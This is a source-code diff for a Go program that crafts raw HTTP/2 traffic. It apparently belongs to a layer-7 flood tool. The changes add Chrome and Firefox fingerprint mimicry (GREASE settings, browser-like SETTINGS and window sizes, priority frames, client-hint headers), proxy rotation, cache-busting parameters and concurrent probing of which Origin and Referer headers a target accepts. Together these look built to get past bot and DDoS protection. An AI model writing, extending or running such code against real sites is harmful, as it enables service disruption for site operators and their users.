@@ -44,34 +44,13 @@ const (
 	MaxRetries  = 2
 
 	MaxPendingQueue = BatchSize * 3
-	MaxLogSeenKeys  = 1024
 	DrainBufSize    = 16384
+
+	OurInitialWindow int64 = 6291456
+	ConnWindowSize   int64 = 0xFFFF + 0xEF0001
 )
 
-var (
-	statOpen   int64
-	statFail   int64
-	statGOAWAY int64
-	statRST    int64
-)
-
-var (
-	logMu       sync.Mutex
-	logSeenOnce = make(map[string]bool)
-)
-
-func logOnce(key, format string, args ...interface{}) {
-	logMu.Lock()
-	if logSeenOnce[key] {
-		logMu.Unlock()
-		return
-	}
-	if len(logSeenOnce) < MaxLogSeenKeys {
-		logSeenOnce[key] = true
-	}
-	logMu.Unlock()
-	fmt.Fprintf(os.Stderr, format+"\n", args...)
-}
+var errConnClose = fmt.Errorf("connection close")
 
 var (
 	globalRandMu sync.Mutex
@@ -88,89 +67,81 @@ func globalIntn(n int) int {
 	return v
 }
 
-var h2ErrNames = map[uint32]string{
-	0x0: "NO_ERROR",
-	0x1: "PROTOCOL_ERROR",
-	0x2: "INTERNAL_ERROR",
-	0x3: "FLOW_CONTROL_ERROR",
-	0x4: "SETTINGS_TIMEOUT",
-	0x5: "STREAM_CLOSED",
-	0x6: "FRAME_SIZE_ERROR",
-	0x7: "REFUSED_STREAM",
-	0x8: "CANCEL",
-	0x9: "COMPRESSION_ERROR",
-	0xa: "CONNECT_ERROR",
-	0xb: "ENHANCE_YOUR_CALM",
-	0xc: "INADEQUATE_SECURITY",
-	0xd: "HTTP_1_1_REQUIRED",
+var greaseSettingsIDs = []uint16{
+	0x0A0A, 0x1A1A, 0x2A2A, 0x3A3A, 0x4A4A, 0x5A5A,
+	0x6A6A, 0x7A7A, 0x8A8A, 0x9A9A, 0xAAAA, 0xBABA,
+	0xCACA, 0xDADA, 0xEAEA, 0xFAFA,
 }
 
-func h2ErrName(code uint32) string {
-	if s, ok := h2ErrNames[code]; ok {
-		return s
-	}
-	return fmt.Sprintf("0x%x", code)
+func pickGreaseSettings() uint16 {
+	return greaseSettingsIDs[globalIntn(len(greaseSettingsIDs))]
 }
 
 type BPF struct {
-	UA          string
-	Accept      string
-	Lang        string
-	Encoding    string
-	SecChUa     string
-	SecChUaMov  string
-	SecChUaPlat string
-	DNT         string
+	UA                     string
+	Accept                 string
+	Lang                   string
+	Encoding               string
+	SecChUa                string
+	SecChUaMov             string
+	SecChUaPlat            string
+	SecChUaFullVersionList string
+	DNT                    string
+	IsFirefox              bool
 }
 
 var PFS = []BPF{
 	{
-		UA:          "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/144.0.0.0 Safari/537.36",
-		Accept:      "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7",
-		Lang:        "en-US,en;q=0.9",
-		Encoding:    "gzip, deflate, br",
-		SecChUa:     `"Chromium";v="144", "Google Chrome";v="144", "Not?A_Brand";v="99"`,
-		SecChUaMov:  "?0",
-		SecChUaPlat: "Windows",
+		UA:                     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/144.0.0.0 Safari/537.36",
+		Accept:                 "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7",
+		Lang:                   "en-US,en;q=0.9",
+		Encoding:               "gzip, deflate, br, zstd",
+		SecChUa:                `"Google Chrome";v="144", "Chromium";v="144", "Not(A:Brand";v="99"`,
+		SecChUaFullVersionList: `"Google Chrome";v="144.0.7559.110", "Chromium";v="144.0.7559.110", "Not(A:Brand";v="99.0.0.0"`,
+		SecChUaMov:             "?0",
+		SecChUaPlat:            "Windows",
 	},
 	{
-		UA:          "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36",
-		Accept:      "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8",
-		Lang:        "en-US,en;q=0.9",
-		Encoding:    "gzip, deflate, br",
-		SecChUa:     `"Chromium";v="143", "Google Chrome";v="143", "Not?A_Brand";v="99"`,
-		SecChUaMov:  "?0",
-		SecChUaPlat: "macOS",
+		UA:                     "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36",
+		Accept:                 "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8",
+		Lang:                   "en-US,en;q=0.9",
+		Encoding:               "gzip, deflate, br, zstd",
+		SecChUa:                `"Google Chrome";v="143", "Chromium";v="143", "Not(A:Brand";v="99"`,
+		SecChUaFullVersionList: `"Google Chrome";v="143.0.7499.169", "Chromium";v="143.0.7499.169", "Not(A:Brand";v="99.0.0.0"`,
+		SecChUaMov:             "?0",
+		SecChUaPlat:            "macOS",
 	},
 	{
-		UA:          "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/145.0.0.0 Safari/537.36 Edg/145.0.0.0",
-		Accept:      "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7",
-		Lang:        "en-US,en;q=0.9",
-		Encoding:    "gzip, deflate, br",
-		SecChUa:     `"Chromium";v="145", "Microsoft Edge";v="145", "Not?A_Brand";v="99"`,
-		SecChUaMov:  "?0",
-		SecChUaPlat: "Windows",
+		UA:                     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/145.0.0.0 Safari/537.36 Edg/145.0.0.0",
+		Accept:                 "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7",
+		Lang:                   "en-US,en;q=0.9",
+		Encoding:               "gzip, deflate, br, zstd",
+		SecChUa:                `"Microsoft Edge";v="145", "Chromium";v="145", "Not(A:Brand";v="99"`,
+		SecChUaFullVersionList: `"Microsoft Edge";v="145.0.3815.57", "Chromium";v="145.0.3815.57", "Not(A:Brand";v="99.0.0.0"`,
+		SecChUaMov:             "?0",
+		SecChUaPlat:            "Windows",
 	},
 	{
-		UA:          "Mozilla/5.0 (Linux; Android 15; SM-S928B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Mobile Safari/537.36",
-		Accept:      "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8",
-		Lang:        "en-US,en;q=0.9",
-		Encoding:    "gzip, deflate, br",
-		SecChUa:     `"Chromium";v="146", "Google Chrome";v="146", "Not?A_Brand";v="99"`,
-		SecChUaMov:  "?1",
-		SecChUaPlat: "Android",
+		UA:                     "Mozilla/5.0 (Linux; Android 15; SM-S928B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Mobile Safari/537.36",
+		Accept:                 "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8",
+		Lang:                   "en-US,en;q=0.9",
+		Encoding:               "gzip, deflate, br, zstd",
+		SecChUa:                `"Google Chrome";v="146", "Chromium";v="146", "Not(A:Brand";v="99"`,
+		SecChUaFullVersionList: `"Google Chrome";v="146.0.7680.55", "Chromium";v="146.0.7680.55", "Not(A:Brand";v="99.0.0.0"`,
+		SecChUaMov:             "?1",
+		SecChUaPlat:            "Android",
 	},
 	{
-		UA:       "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:135.0) Gecko/20100101 Firefox/135.0",
-		Accept:   "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8",
-		Lang:     "en-US,en;q=0.9",
-		Encoding: "gzip, deflate, br",
-		DNT:      "1",
+		UA:        "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:135.0) Gecko/20100101 Firefox/135.0",
+		Accept:    "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8",
+		Lang:      "en-US,en;q=0.9",
+		Encoding:  "gzip, deflate, br, zstd",
+		DNT:       "1",
+		IsFirefox: true,
 	},
 }
 
 var CBP = []string{"_", "cb", "rnd", "ts", "cache", "v", "ver", "t", "q", "s", "page", "id", "rand", "random"}
-var COOKIES = []string{"session", "__cfduid", "_ga", "_gid", "visitor", "token", "cf_clearance", "__cf_bm"}
 
 type headerItem struct {
 	name, value string
@@ -185,22 +156,35 @@ type supportedHeaders struct {
 	TrueClientIP  bool
 }
 
-type probeConfig struct {
-	MaxPath        int
-	MaxHeader      int
-	Supported      supportedHeaders
-	HTTPVersion    string
-	ValidOrigins   []string
-	ValidUAs       []string
-	ValidReferers  []string
-	ValidEncodings []string
-	ValidCache     []string
+type originRefererPair struct {
+	Origin  string
+	Referer string
 }
 
-var ifModifiedSince = time.Now().AddDate(-1, 0, 0).Format(time.RFC1123)
+type probeConfig struct {
+	MaxPath             int
+	MaxHeader           int
+	Supported           supportedHeaders
+	HTTPVersion         string
+	ValidUAs            []string
+	ValidEncodings      []string
+	ValidCache          []string
+	ValidProfiles       []BPF
+	ValidOriginReferers []originRefererPair
+}
+
+func contains(s []string, v string) bool {
+	for _, x := range s {
+		if x == v {
+			return true
+		}
+	}
+	return false
+}
 
 var proxyPool []*url.URL
 var defaultProxyScheme = "http"
+var sharedSessionCache = tls.NewLRUClientSessionCache(256)
 
 func init() {
 	runtime.GOMAXPROCS(runtime.NumCPU())
@@ -208,7 +192,10 @@ func init() {
 
 func closeOnCancel(ctx context.Context, c io.Closer) func() {
 	done := make(chan struct{})
+	var wg sync.WaitGroup
+	wg.Add(1)
 	go func() {
+		defer wg.Done()
 		select {
 		case <-ctx.Done():
 			c.Close()
@@ -217,6 +204,7 @@ func closeOnCancel(ctx context.Context, c io.Closer) func() {
 	}()
 	return func() {
 		close(done)
+		wg.Wait()
 	}
 }
 
@@ -356,10 +344,11 @@ func huffmanEncode(s string) []byte {
 }
 
 type HpackEncoder struct {
-	static  [][2]string
-	dyn     [][2]string
-	dynSize int
-	maxSize int
+	static                 [][2]string
+	dyn                    [][2]string
+	dynSize                int
+	maxSize                int
+	pendingTableSizeUpdate bool
 }
 
 func NewHpackEncoder() *HpackEncoder {
@@ -520,12 +509,34 @@ func (e *HpackEncoder) shouldIndex(name, value string) bool {
 		return false
 	}
 	switch name {
-	case "cookie", "if-none-match", "range":
+	case "if-none-match", "range":
 		return false
 	case ":path":
 		return len(value) < 32
 	}
 	return true
+}
+
+func (e *HpackEncoder) shouldNeverIndex(name string) bool {
+	switch name {
+	case "authorization":
+		return true
+	}
+	return false
+}
+
+func (e *HpackEncoder) emitTableSizeUpdate(buf *bytes.Buffer) {
+	if !e.pendingTableSizeUpdate {
+		return
+	}
+	size := e.maxSize
+	if size < 31 {
+		buf.WriteByte(0x20 | byte(size))
+	} else {
+		buf.WriteByte(0x3F)
+		encodeVarInt(size-31, buf)
+	}
+	e.pendingTableSizeUpdate = false
 }
 
 func encodeIndexed(idx int, buf *bytes.Buffer) {
@@ -550,6 +561,20 @@ func (e *HpackEncoder) EncodeHeader(name, value string, buf *bytes.Buffer) {
 	nameIdx := e.findStaticName(name)
 	if nameIdx == 0 {
 		nameIdx = e.findDynName(name)
+	}
+
+	if e.shouldNeverIndex(name) {
+		if nameIdx > 0 && nameIdx < 15 {
+			buf.WriteByte(0x10 | byte(nameIdx))
+		} else if nameIdx > 0 {
+			buf.WriteByte(0x1F)
+			encodeVarInt(nameIdx-15, buf)
+		} else {
+			buf.WriteByte(0x10)
+			e.encodeString(name, buf)
+		}
+		e.encodeString(value, buf)
+		return
 	}
 
 	if e.shouldIndex(name, value) {
@@ -579,6 +604,7 @@ func (e *HpackEncoder) EncodeHeader(name, value string, buf *bytes.Buffer) {
 }
 
 func (e *HpackEncoder) EncodeHeaders(headers []headerItem, buf *bytes.Buffer) {
+	e.emitTableSizeUpdate(buf)
 	for _, h := range headers {
 		e.EncodeHeader(h.name, h.value, buf)
 	}
@@ -603,7 +629,18 @@ func buildSettings(pairs [][2]uint32) []byte {
 	return buf
 }
 
-var settingsFrm = buildSettings([][2]uint32{{0x02, 0}})
+func buildInitialSettings() []byte {
+	pairs := [][2]uint32{
+		{0x01, 65536},
+		{0x02, 0},
+		{0x04, 6291456},
+		{0x06, 262144},
+		{0x03, 1000},
+		{0x05, 16384},
+		{uint32(pickGreaseSettings()), 0},
+	}
+	return buildSettings(pairs)
+}
 
 func buildWindowUpdate(streamID, increment uint32) []byte {
 	var buf [13]byte
@@ -614,7 +651,20 @@ func buildWindowUpdate(streamID, increment uint32) []byte {
 	return buf[:]
 }
 
-var connWindowUpdate = buildWindowUpdate(0, 0x3FFF0000)
+var connWindowUpdate = buildWindowUpdate(0, 0xEF0001)
+
+func buildPriorityUpdate(streamID uint32, fieldValue string) []byte {
+	payload := make([]byte, 4+len(fieldValue))
+	binary.BigEndian.PutUint32(payload[0:4], streamID)
+	copy(payload[4:], fieldValue)
+	frame := make([]byte, 0, 9+len(payload))
+	n := uint32(len(payload))
+	frame = append(frame, byte(n>>16), byte(n>>8), byte(n))
+	frame = append(frame, 0x10, 0x00)
+	frame = append(frame, 0x00, 0x00, 0x00, 0x00)
+	frame = append(frame, payload...)
+	return frame
+}
 
 func buildHeadersFrame(streamID uint32, payload []byte, buf *bytes.Buffer) {
 	var hdr [9]byte
@@ -888,6 +938,7 @@ func dialTLS(ctx context.Context, host string, alpn []string, proxy *url.URL) (*
 		MinVersion:         tls.VersionTLS12,
 		MaxVersion:         tls.VersionTLS13,
 		NextProtos:         alpn,
+		ClientSessionCache: sharedSessionCache,
 		CipherSuites: []uint16{
 			tls.TLS_AES_128_GCM_SHA256,
 			tls.TLS_AES_256_GCM_SHA384,
@@ -961,6 +1012,7 @@ func (p *probeConn) ensure() error {
 
 func (p *probeConn) close() {
 	if p.conn != nil {
+		p.conn.SetWriteDeadline(time.Now().Add(time.Second))
 		p.conn.Close()
 		p.conn = nil
 	}
@@ -1130,7 +1182,10 @@ func HSUPPORT(host string) string {
 	if err != nil {
 		return "unknown"
 	}
-	defer c.Close()
+	defer func() {
+		c.SetWriteDeadline(time.Now().Add(time.Second))
+		c.Close()
+	}()
 	proto := c.ConnectionState().NegotiatedProtocol
 	switch proto {
 	case "h2":
@@ -1141,34 +1196,101 @@ func HSUPPORT(host string) string {
 	return "H3"
 }
 
-func ORIGIN(host, path string) []string {
-	pc := &probeConn{host: host}
-	defer pc.close()
-	candidates := []string{
-		"https://" + host,
-		"https://www.google.com",
-		"https://www.bing.com",
-		"https://www.yahoo.com",
-		"",
+func ORIGIN_REFERER(host, path string) []originRefererPair {
+	type candidate struct {
+		origin  string
+		referer string
 	}
-	var valid []string
-	for _, origin := range candidates {
-		h := []headerItem{{"user-agent", "Mozilla/5.0"}}
-		if origin != "" {
-			h = append(h, headerItem{"origin", origin})
-		}
-		st, err := pc.request("HEAD", path, h)
-		if err != nil {
+
+	candidates := []candidate{
+		{"", ""},
+		{"https://" + host, "https://" + host + "/"},
+		{"https://www.google.com", "https://www.google.com/search?q=" + host},
+		{"https://www.bing.com", "https://www.bing.com/search?q=" + host},
+		{"https://www.yahoo.com", "https://www.yahoo.com/search?p=" + host},
+	}
+
+	type testCase struct {
+		origin  string
+		referer string
+		kind    string
+	}
+
+	var tests []testCase
+	for _, c := range candidates {
+		if c.origin == "" && c.referer == "" {
+			tests = append(tests, testCase{kind: "none"})
 			continue
 		}
-		if http1Status(st) {
-			valid = append(valid, origin)
+		if c.origin != "" && c.referer != "" {
+			tests = append(tests, testCase{c.origin, c.referer, "both"})
+		}
+		if c.origin != "" {
+			tests = append(tests, testCase{c.origin, "", "origin-only"})
+		}
+		if c.referer != "" {
+			tests = append(tests, testCase{"", c.referer, "referer-only"})
 		}
 	}
-	if len(valid) == 0 {
-		valid = append(valid, "https://"+host)
+
+	results := make([]bool, len(tests))
+	work := make(chan int, len(tests))
+	for i := range tests {
+		work <- i
 	}
-	return valid
+	close(work)
+
+	const numWorkers = 4
+	var wg sync.WaitGroup
+	for w := 0; w < numWorkers; w++ {
+		wg.Add(1)
+		go func() {
+			defer wg.Done()
+			pc := &probeConn{host: host}
+			defer pc.close()
+			for i := range work {
+				tc := tests[i]
+				h := []headerItem{{"user-agent", "Mozilla/5.0"}}
+				if tc.origin != "" {
+					h = append(h, headerItem{"origin", tc.origin})
+				}
+				if tc.referer != "" {
+					h = append(h, headerItem{"referer", tc.referer})
+				}
+				st, err := pc.request("HEAD", path, h)
+				results[i] = err == nil && http1Status(st)
+			}
+		}()
+	}
+	wg.Wait()
+
+	var pairs []originRefererPair
+	seen := make(map[string]bool)
+	for i, tc := range tests {
+		if !results[i] {
+			continue
+		}
+		var p originRefererPair
+		switch tc.kind {
+		case "none":
+			p = originRefererPair{}
+		case "both":
+			p = originRefererPair{tc.origin, tc.referer}
+		case "origin-only":
+			p = originRefererPair{tc.origin, ""}
+		case "referer-only":
+			p = originRefererPair{"", tc.referer}
+		}
+		key := p.Origin + "|" + p.Referer
+		if !seen[key] {
+			seen[key] = true
+			pairs = append(pairs, p)
+		}
+	}
+	if len(pairs) == 0 {
+		pairs = append(pairs, originRefererPair{})
+	}
+	return pairs
 }
 
 func UA_TEST(host, path string) []string {
@@ -1196,40 +1318,17 @@ func UA_TEST(host, path string) []string {
 	return valid
 }
 
-func REFFERER(host, path string) []string {
-	pc := &probeConn{host: host}
-	defer pc.close()
-	refs := []string{
-		"https://" + host + "/",
-		"https://www.google.com/search?q=" + host,
-		"https://www.bing.com/search?q=" + host,
-		"https://www.yahoo.com/search?p=" + host,
-		"",
-	}
-	var valid []string
-	for _, ref := range refs {
-		h := []headerItem{{"user-agent", "Mozilla/5.0"}}
-		if ref != "" {
-			h = append(h, headerItem{"referer", ref})
-		}
-		st, err := pc.request("HEAD", path, h)
-		if err != nil {
-			continue
-		}
-		if http1Status(st) {
-			valid = append(valid, ref)
-		}
-	}
-	if len(valid) == 0 {
-		valid = append(valid, "https://"+host+"/")
-	}
-	return valid
-}
-
 func ENCOD(host, path string) []string {
 	pc := &probeConn{host: host}
 	defer pc.close()
-	encs := []string{"gzip, deflate, br", "gzip, deflate", "gzip", "br", "identity"}
+	encs := []string{
+		"gzip, deflate, br, zstd",
+		"gzip, deflate, br",
+		"gzip, deflate",
+		"gzip",
+		"br",
+		"identity",
+	}
 	var valid []string
 	for _, enc := range encs {
 		st, err := pc.request("HEAD", path, []headerItem{
@@ -1244,7 +1343,7 @@ func ENCOD(host, path string) []string {
 		}
 	}
 	if len(valid) == 0 {
-		valid = append(valid, "gzip, deflate, br")
+		valid = append(valid, "gzip, deflate, br, zstd")
 	}
 	return valid
 }
@@ -1279,11 +1378,13 @@ type H2Conn struct {
 	streamID             uint32
 	closed               int32
 	goaway               int32
+	lastGoawayStream     uint32
 	maxFrameSize         uint32
 	maxConcurrentStreams uint32
 	maxHeaderListSize    uint32
 	activeStreams        int32
 	streamDoneCh         chan struct{}
+	drainWG              sync.WaitGroup
 }
 
 func openH2Conn(ctx context.Context, host string, proxy *url.URL) (*H2Conn, error) {
@@ -1303,9 +1404,19 @@ func openH2Conn(ctx context.Context, host string, proxy *url.URL) (*H2Conn, erro
 		c.Close()
 		return nil, err
 	}
-	if _, err := c.Write(settingsFrm); err != nil {
+	if _, err := c.Write(buildInitialSettings()); err != nil {
 		c.Close()
 		return nil, err
+	}
+	if _, err := c.Write(connWindowUpdate); err != nil {
+		c.Close()
+		return nil, err
+	}
+	for _, sid := range []uint32{1, 3, 5, 7} {
+		if _, err := c.Write(buildPriorityUpdate(sid, "u=3, i")); err != nil {
+			c.Close()
+			return nil, err
+		}
 	}
 
 	c.SetReadDeadline(time.Now().Add(5 * time.Second))
@@ -1358,15 +1469,12 @@ func openH2Conn(ctx context.Context, host string, proxy *url.URL) (*H2Conn, erro
 		c.Close()
 		return nil, err
 	}
-	if _, err := c.Write(connWindowUpdate); err != nil {
-		c.Close()
-		return nil, err
-	}
 	c.SetReadDeadline(time.Time{})
 
 	enc := NewHpackEncoder()
 	if maxEncoderTable > 0 && maxEncoderTable < enc.maxSize {
 		enc.maxSize = maxEncoderTable
+		enc.pendingTableSizeUpdate = true
 	}
 
 	return &H2Conn{
@@ -1379,31 +1487,39 @@ func openH2Conn(ctx context.Context, host string, proxy *url.URL) (*H2Conn, erro
 	}, nil
 }
 
-func (c *H2Conn) isClosed() bool { return atomic.LoadInt32(&c.closed) == 1 }
+func (c *H2Conn) isClosed() bool  { return atomic.LoadInt32(&c.closed) == 1 }
 func (c *H2Conn) hadGoaway() bool { return atomic.LoadInt32(&c.goaway) > 0 }
 
 func (c *H2Conn) close() {
 	if atomic.CompareAndSwapInt32(&c.closed, 0, 1) {
+		c.tlsConn.SetWriteDeadline(time.Now().Add(time.Second))
 		c.tlsConn.Close()
 	}
 }
 
-func (c *H2Conn) nextStreamID() uint32 {
+func (c *H2Conn) nextStreamID() (uint32, bool) {
 	for {
 		cur := atomic.LoadUint32(&c.streamID)
+		if cur >= uint32(MaxStreamID-1) {
+			return 0, false
+		}
 		var next uint32
-		if cur == 0 || cur+2 > MaxStreamID {
+		if cur == 0 {
 			next = 1
 		} else {
 			next = cur + 2
 		}
 		if atomic.CompareAndSwapUint32(&c.streamID, cur, next) {
-			return next
+			return next, true
 		}
 	}
 }
 
 func (c *H2Conn) signalStreamDone() {
+	cur := atomic.LoadInt32(&c.activeStreams)
+	if cur <= 0 {
+		return
+	}
 	atomic.AddInt32(&c.activeStreams, -1)
 	select {
 	case c.streamDoneCh <- struct{}{}:
@@ -1411,9 +1527,23 @@ func (c *H2Conn) signalStreamDone() {
 	}
 }
 
+type pendingContState struct {
+	streamID  uint32
+	endStream bool
+}
+
 func (c *H2Conn) drain(ctx context.Context) {
 	hdr := make([]byte, 9)
 	buf := make([]byte, DrainBufSize)
+
+	connWindow := ConnWindowSize
+	halfConnWindow := ConnWindowSize / 2
+	halfStreamWindow := OurInitialWindow / 2
+	streamWindows := make(map[uint32]int64)
+
+	var expectingContinuation bool
+	var expectingContinuationStream uint32
+	var pendingCont pendingContState
 
 	for ctx.Err() == nil && !c.isClosed() {
 		c.tlsConn.SetReadDeadline(time.Now().Add(30 * time.Second))
@@ -1450,25 +1580,66 @@ func (c *H2Conn) drain(ctx context.Context) {
 			}
 		}
 
+		if expectingContinuation {
+			if ftype != 0x09 || streamID != expectingContinuationStream {
+				c.close()
+				return
+			}
+		} else if ftype == 0x09 {
+			c.close()
+			return
+		}
+
 		switch ftype {
 		case 0x00:
+			if length > 0 {
+				connWindow -= int64(length)
+				if connWindow < halfConnWindow {
+					inc := uint32(ConnWindowSize - connWindow)
+					c.writeRaw(buildWindowUpdate(0, inc))
+					connWindow = ConnWindowSize
+				}
+
+				sw, ok := streamWindows[streamID]
+				if !ok {
+					sw = OurInitialWindow
+				}
+				sw -= int64(length)
+				if sw < halfStreamWindow {
+					inc := uint32(OurInitialWindow - sw)
+					c.writeRaw(buildWindowUpdate(streamID, inc))
+					sw = OurInitialWindow
+				}
+				streamWindows[streamID] = sw
+			}
 			if flags&0x01 != 0 && streamID > 0 {
 				c.signalStreamDone()
+				delete(streamWindows, streamID)
 			}
+
 		case 0x01:
-			if flags&0x01 != 0 && streamID > 0 {
-				c.signalStreamDone()
+			hasEndStream := flags&0x01 != 0
+			hasEndHeaders := flags&0x04 != 0
+			if hasEndHeaders {
+				if hasEndStream && streamID > 0 {
+					c.signalStreamDone()
+				}
+			} else {
+				expectingContinuation = true
+				expectingContinuationStream = streamID
+				if hasEndStream {
+					pendingCont.streamID = streamID
+					pendingCont.endStream = true
+				}
 			}
+
+		case 0x02:
 		case 0x03:
-			atomic.AddInt64(&statRST, 1)
 			if streamID > 0 {
 				c.signalStreamDone()
+				delete(streamWindows, streamID)
 			}
-			if len(payload) >= 4 {
-				errCode := binary.BigEndian.Uint32(payload[0:4])
-				key := fmt.Sprintf("rst-%x", errCode)
-				logOnce(key, "[RST_STREAM] stream=%d err=0x%x (%s)", streamID, errCode, h2ErrName(errCode))
-			}
+
 		case 0x04:
 			if flags&0x01 == 0 {
 				if len(payload) >= 6 {
@@ -1491,31 +1662,48 @@ func (c *H2Conn) drain(ctx context.Context) {
 						}
 					}
 				}
-				c.writeMu.Lock()
-				c.tlsConn.Write(settingsAck)
-				c.writeMu.Unlock()
+				c.writeRaw(settingsAck)
 			}
+
+		case 0x05:
+			if streamID > 0 {
+				var rst [13]byte
+				binary.BigEndian.PutUint32(rst[0:4], uint32(4)<<8|0x03)
+				rst[4] = 0x00
+				binary.BigEndian.PutUint32(rst[5:9], streamID)
+				binary.BigEndian.PutUint32(rst[9:13], 0x1)
+				c.writeRaw(rst[:])
+			}
+
 		case 0x06:
 			if flags&0x01 == 0 && len(payload) == 8 {
 				var pong [17]byte
 				binary.BigEndian.PutUint32(pong[0:4], 8<<8|0x06)
 				pong[4] = 0x01
 				copy(pong[9:17], payload)
-				c.writeMu.Lock()
-				c.tlsConn.Write(pong[:])
-				c.writeMu.Unlock()
+				c.writeRaw(pong[:])
 			}
+
 		case 0x07:
 			atomic.StoreInt32(&c.goaway, 1)
-			atomic.AddInt64(&statGOAWAY, 1)
 			if len(payload) >= 8 {
 				lastStream := binary.BigEndian.Uint32(payload[0:4]) & 0x7fffffff
-				errCode := binary.BigEndian.Uint32(payload[4:8])
-				key := fmt.Sprintf("goaway-%x", errCode)
-				logOnce(key, "[GOAWAY] last_stream=%d err=0x%x (%s)", lastStream, errCode, h2ErrName(errCode))
+				atomic.StoreUint32(&c.lastGoawayStream, lastStream)
 			}
 			c.close()
 			return
+
+		case 0x09:
+			if flags&0x04 != 0 {
+				expectingContinuation = false
+				if pendingCont.endStream && pendingCont.streamID == streamID {
+					c.signalStreamDone()
+					pendingCont.endStream = false
+					pendingCont.streamID = 0
+				}
+			}
+
+		case 0x0b:
 		}
 	}
 }
@@ -1542,37 +1730,42 @@ func pick(rng *rand.Rand, s []string) string {
 	return s[rng.Intn(len(s))]
 }
 
-func generateRequest(rng *rand.Rand, host, path, cookie string, cfg probeConfig, maxHeaderList uint32) []headerItem {
-	prof := PFS[rng.Intn(len(PFS))]
-
-	isFirefox := prof.SecChUa == ""
-
-	ua := pick(rng, cfg.ValidUAs)
-	if ua == "" {
-		ua = prof.UA
+func dedupHeaders(h []headerItem) []headerItem {
+	result := make([]headerItem, 0, len(h))
+	seen := make(map[string]bool)
+	for _, item := range h {
+		if strings.HasPrefix(item.name, ":") {
+			result = append(result, item)
+			continue
+		}
+		if seen[item.name] {
+			continue
+		}
+		seen[item.name] = true
+		result = append(result, item)
 	}
+	return result
+}
+
+func generateRequest(rng *rand.Rand, host, path string, cfg probeConfig, maxHeaderList uint32) []headerItem {
+	profiles := cfg.ValidProfiles
+	if len(profiles) == 0 {
+		profiles = PFS
+	}
+	prof := profiles[rng.Intn(len(profiles))]
+
+	isFirefox := prof.IsFirefox
+	ua := prof.UA
 
 	enc := prof.Encoding
-	encValid := false
-	for _, e := range cfg.ValidEncodings {
-		if e == enc {
-			encValid = true
-			break
-		}
-	}
-	if !encValid {
-		enc = pick(rng, cfg.ValidEncodings)
-		if enc == "" {
-			enc = prof.Encoding
-		}
+	if len(cfg.ValidEncodings) > 0 && !contains(cfg.ValidEncodings, enc) {
+		enc = cfg.ValidEncodings[rng.Intn(len(cfg.ValidEncodings))]
 	}
 
 	cc := pick(rng, cfg.ValidCache)
 	if cc == "" {
 		cc = "no-cache"
 	}
-	origin := pick(rng, cfg.ValidOrigins)
-	referer := pick(rng, cfg.ValidReferers)
 
 	var secFetchMode, secFetchDest, secFetchUser string
 	switch rng.Intn(10) {
@@ -1587,6 +1780,27 @@ func generateRequest(rng *rand.Rand, host, path, cookie string, cfg probeConfig,
 		secFetchDest = "document"
 		secFetchUser = "?1"
 	}
+
+	var pair originRefererPair
+	validPairs := cfg.ValidOriginReferers
+	if secFetchMode == "navigate" {
+		var filtered []originRefererPair
+		for _, p := range validPairs {
+			if p.Origin == "" {
+				filtered = append(filtered, p)
+			}
+		}
+		if len(filtered) > 0 {
+			validPairs = filtered
+		} else {
+			validPairs = []originRefererPair{{}}
+		}
+	}
+	if len(validPairs) > 0 {
+		pair = validPairs[rng.Intn(len(validPairs))]
+	}
+	origin := pair.Origin
+	referer := pair.Referer
 
 	final := path
 	if rng.Intn(4) == 0 {
@@ -1681,6 +1895,9 @@ func generateRequest(rng *rand.Rand, host, path, cookie string, cfg probeConfig,
 				headerItem{"sec-ch-ua-mobile", prof.SecChUaMov},
 				headerItem{"sec-ch-ua-platform", prof.SecChUaPlat},
 			)
+			if secFetchMode == "navigate" && prof.SecChUaFullVersionList != "" {
+				h = append(h, headerItem{"sec-ch-ua-full-version-list", prof.SecChUaFullVersionList})
+			}
 		}
 		h = append(h, headerItem{"user-agent", ua})
 		h = append(h, headerItem{"accept", prof.Accept})
@@ -1697,7 +1914,9 @@ func generateRequest(rng *rand.Rand, host, path, cookie string, cfg probeConfig,
 	h = append(h, headerItem{"cache-control", cc})
 
 	if rng.Intn(3) == 0 {
-		h = append(h, headerItem{"if-modified-since", ifModifiedSince})
+		daysAgo := 1 + rng.Intn(365)
+		ifs := time.Now().AddDate(0, 0, -daysAgo).Format(time.RFC1123)
+		h = append(h, headerItem{"if-modified-since", ifs})
 	}
 
 	h = append(h, headerItem{"range", "bytes=0-"})
@@ -1706,18 +1925,6 @@ func generateRequest(rng *rand.Rand, host, path, cookie string, cfg probeConfig,
 	if origin != "" {
 		h = append(h, headerItem{"origin", origin})
 	}
